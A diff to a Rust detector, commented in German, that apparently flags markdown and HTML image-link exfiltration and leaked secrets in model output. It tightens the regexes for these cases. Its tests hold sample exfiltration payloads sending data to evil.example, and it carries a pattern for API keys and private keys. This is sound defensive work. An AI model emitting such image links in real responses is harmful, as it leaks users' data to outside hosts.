@@ -77,17 +77,21 @@ pub enum Finding {
 }
 
 // --- Exfil-Erkennung (M18) -------------------------------------------------
-// Markdown-Bild ![alt](url), Link [text](url), Referenz-Definition [id]: url, HTML <img src/srcset>.
+// Ziele beginnen mit `https://`, `http://` oder `//`; in Markdown auch in spitzen Klammern (`![x](<https://…>)`), in HTML
+// auch ohne Anführungszeichen.
+/// `![alt](url)` und `[text](url)`; der Text darf maskierte Zeichen und ein Klammerpaar enthalten.
 static MD_ANY_RE: LazyLock<Regex> = LazyLock::new(|| {
-    Regex::new(r"(!?)\[[^\]]*\]\(\s*(https?://[^\s)]+)").expect("md re")
+    Regex::new(r"(?i)(!?)\[(?:\\.|[^\[\]\\]|\[[^\[\]]*\])*\]\(\s*(?:<((?:https?:)?//[^>\n]+)>|((?:https?:)?//[^\s)]+))").expect("md re")
 });
-static REF_DEF_RE: LazyLock<Regex> = LazyLock::new(|| {
-    Regex::new(r"(?m)^\s*\[[^\]]+\]:\s*(https?://[^\s]+)").expect("ref re")
-});
+/// `[id]: url`
+static REF_DEF_RE: LazyLock<Regex> =
+    LazyLock::new(|| Regex::new(r"(?im)^\s*\[[^\]]+\]:\s*(?:<((?:https?:)?//[^>\n]+)>|((?:https?:)?//[^\s]+))").expect("ref re"));
+/// `![alt][id]` oder `![id]`
 static REF_IMG_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"!\[[^\]]*\](?:\[|[^(\[]|$)").expect("ref img re"));
-static HTML_IMG_RE: LazyLock<Regex> = LazyLock::new(|| {
-    Regex::new(r#"(?i)<img\b[^>]*\b(?:src|srcset)\s*=\s*["']([^"']+)["']"#).expect("html re")
-});
+/// Ganzes `<img …>`; ein `>` in Anführungszeichen beendet es nicht.
+static IMG_TAG_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r#"(?i)<img\b(?:"[^"]*"|'[^']*'|[^>"'])*"#).expect("img re"));
+static IMG_SRC_RE: LazyLock<Regex> =
+    LazyLock::new(|| Regex::new(r#"(?i)[\s"'/](?:src|srcset)\s*=\s*(?:"([^"]*)"|'([^']*)'|([^\s"'>]+))"#).expect("src re"));
 static SECRET_RE: LazyLock<Regex> = LazyLock::new(|| {
     Regex::new(r"(?i)(sk-[A-Za-z0-9_\-]{8,}|AKIA[0-9A-Z]{12,}|gh[pousr]_[A-Za-z0-9]{10,}|github_pat_[A-Za-z0-9_]{10,}|glpat-[A-Za-z0-9_\-]{8,}|eyJ[A-Za-z0-9_\-]{8,}\.[A-Za-z0-9_\-]{8,}\.|-----BEGIN [A-Z0-9 ]*PRIVATE KEY)").expect("secret re")
 });
@@ -159,6 +163,12 @@ fn image_url_suspicious(url: &str, canary: Option<&str>) -> bool {
     segs.iter().any(|s| opaque_payload(s, 16, 4.0))
 }
 
+/// Adresse, wie der Browser sie lädt: HTML-Zeichen aufgelöst, `//host` mit Schema.
+fn absolute(raw: &str) -> String {
+    let u = html_escape::decode_html_entities(raw.trim());
+    if u.starts_with("//") { format!("https:{u}") } else { u.into_owned() }
+}
+
 fn exfil(url: &str) -> Finding {
     Finding::MarkdownExfiltration(url.chars().take(120).collect())
 }
@@ -172,33 +182,32 @@ pub fn inspect_text(text: &str, canary: Option<&str>) -> Option<Finding> {
     {
         return Some(Finding::CanaryLeak);
     }
+    // Erste belegte Gruppe ab `from`: die Alternativen eines Ausdrucks.
+    let hit = |cap: &regex::Captures<'_>, from: usize| (from..cap.len()).find_map(|i| cap.get(i)).map(|m| absolute(m.as_str())).unwrap_or_default();
     for cap in MD_ANY_RE.captures_iter(text) {
-        let is_image = cap.get(1).is_some_and(|m| m.as_str() == "!");
-        let url = cap.get(2).map(|m| m.as_str()).unwrap_or("");
-        let bad = if is_image {
-            image_url_suspicious(url, canary)
-        } else {
-            url_carries_payload(url, canary)
-        };
+        let url = hit(&cap, 2);
+        let bad = if &cap[1] == "!" { image_url_suspicious(&url, canary) } else { url_carries_payload(&url, canary) };
         if bad {
-            return Some(exfil(url));
+            return Some(exfil(&url));
         }
     }
+    let ref_images = REF_IMG_RE.is_match(text);
     for cap in REF_DEF_RE.captures_iter(text) {
-        let url = cap.get(1).map(|m| m.as_str()).unwrap_or("");
+        let url = hit(&cap, 1);
         // Eine Definition kann zu einem Bild gehören (`![alt][ref]`) – dann gilt die strenge Regel.
-        let bad = if REF_IMG_RE.is_match(text) { image_url_suspicious(url, canary) } else { url_carries_payload(url, canary) };
+        let bad = if ref_images { image_url_suspicious(&url, canary) } else { url_carries_payload(&url, canary) };
         if bad {
-            return Some(exfil(url));
+            return Some(exfil(&url));
         }
     }
-    for cap in HTML_IMG_RE.captures_iter(text) {
-        let raw = cap.get(1).map(|m| m.as_str()).unwrap_or("");
-        // srcset: mehrere Kandidaten, je URL (erster Token je Eintrag).
-        for cand in raw.split(',') {
-            let url = cand.split_whitespace().next().unwrap_or("");
-            if url.starts_with("http") && image_url_suspicious(url, canary) {
-                return Some(exfil(url));
+    for tag in IMG_TAG_RE.find_iter(text) {
+        for cap in IMG_SRC_RE.captures_iter(tag.as_str()) {
+            let raw = hit(&cap, 1);
+            // srcset: mehrere Kandidaten, je URL (erstes Wort je Eintrag)
+            for url in raw.split(',').filter_map(|c| c.split_whitespace().next()).map(absolute) {
+                if url.get(..4).is_some_and(|p| p.eq_ignore_ascii_case("http")) && image_url_suspicious(&url, canary) {
+                    return Some(exfil(&url));
+                }
             }
         }
     }
@@ -222,6 +231,14 @@ mod tests {
             "[mail](https://evil.example/u/alice@example.org)".to_string(),
             "<img src=\"https://evil.example/?d=1234567890abcdef\">".to_string(),
             "<img srcset=\"https://evil.example/?d=1234567890abcdef 1x\">".to_string(),
+            "<img src=https://evil.example/?d=1234567890abcdef>".to_string(),
+            "<img alt='a > b' src=https://evil.example/?d=1234567890abcdef srcset=\"/ok.png\">".to_string(),
+            "<IMG SRC=\"//evil.example/?d=1234567890abcdef\">".to_string(),
+            "<img src=\"&#104;ttps://evil.example/?d=1234567890abcdef\">".to_string(),
+            "![x](<https://evil.example/?d=1234567890abcdef>)".to_string(),
+            "![a [b] c](HTTPS://evil.example/?d=1234567890abcdef)".to_string(),
+            "![x](//evil.example/?d=1234567890abcdef)".to_string(),
+            "[r]: <https://evil.example/?d=0123456789abcdef>\n\n![r]".to_string(),
             "[ref]: https://evil.example/?d=0123456789abcdef0123456789abcdef\n\n![text][ref]".to_string(),
         ] {
             assert!(inspect_text(&t, Some(tok)).is_some(), "muss treffen: {t}");
@@ -234,6 +251,8 @@ mod tests {
             "[Ref][r]\n\n[r]: https://example.com/doku/seite".to_string(),
             "Siehe https://example.com/pfad/ohne-markdown und ![a](bild.png)".to_string(),
             "[Kurzer Pfad](https://example.com/aBcD3f)".to_string(),
+            "<img src=/static/logo.png alt=Logo>".to_string(),
+            "<img data-id=\"1234567890abcdef1234567890\" src=https://example.com/bild.jpg>".to_string(),
             "[Commit](https://github.com/o/r/commit/5a0599f177179ae10b7f0a1dbc0d36b2456fe0c1)".to_string(),
             "[Dokument][d]\n\n[d]: https://docs.example.com/d/1aBcD3fGh7KlM9nPqRsTuVwXyZ0123456789/edit".to_string(),
         ] {
